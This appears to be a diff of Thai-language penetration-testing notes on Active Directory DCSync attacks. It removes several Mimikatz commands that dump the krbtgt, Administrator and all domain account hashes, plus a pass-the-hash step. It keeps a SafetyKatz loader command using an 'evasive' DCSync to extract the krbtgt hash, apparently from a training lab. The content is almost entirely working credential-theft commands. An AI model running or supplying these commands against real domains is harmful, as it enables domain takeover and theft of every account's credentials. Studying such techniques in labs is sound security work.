@@ -18,38 +18,9 @@
 
 ### [[Mimikatz]]
 
-**วิธีที่ 1: Mimikatz — ดึง user เดียว (เช่น krbtgt)**
 
-```powershell
-mimikatz # lsadump::dcsync /domain:corp.local /user:krbtgt
-```
 
-**วิธีที่ 2: Mimikatz — ดึง Administrator**
-
-```powershell
-mimikatz # lsadump::dcsync /domain:corp.local /user:Administrator
-```
-
-**วิธีที่ 3: Mimikatz — ดึงทุกบัญชีในโดเมน (all)**
-
-```powershell
-mimikatz # lsadump::dcsync /domain:corp.local /all /csv
-```
-
-**วิธีที่ 4: ใช้ credential คนอื่น (ไม่ใช่ session ปัจจุบัน)**
-
-```powershell
-mimikatz # privilege::debug
-mimikatz # sekurlsa::pth /user:svc_backup /domain:corp.local /ntlm:<hash> /run:powershell.exe
-# แล้วเปิด powershell ใหม่จาก session นั้นมารัน dcsync อีกที
-```
-
-**วิธีที่ 5: ใช้ SafetyKatz.exe**
-```
-SafetyKatz.exe "lsadump::dcsync /user:dcorp\krbtgt" "exit"
-```
-
-**ดึง krbtgt** (เป้าหมักหลัก):
+**ดึง krbtgt**:
 ```powershell
 C:\AD\Tools\Loader.exe -path C:\AD\Tools\SafetyKatz.exe -args "lsadump::evasive-dcsync /user:dcorp\krbtgt" "exit"
 ```
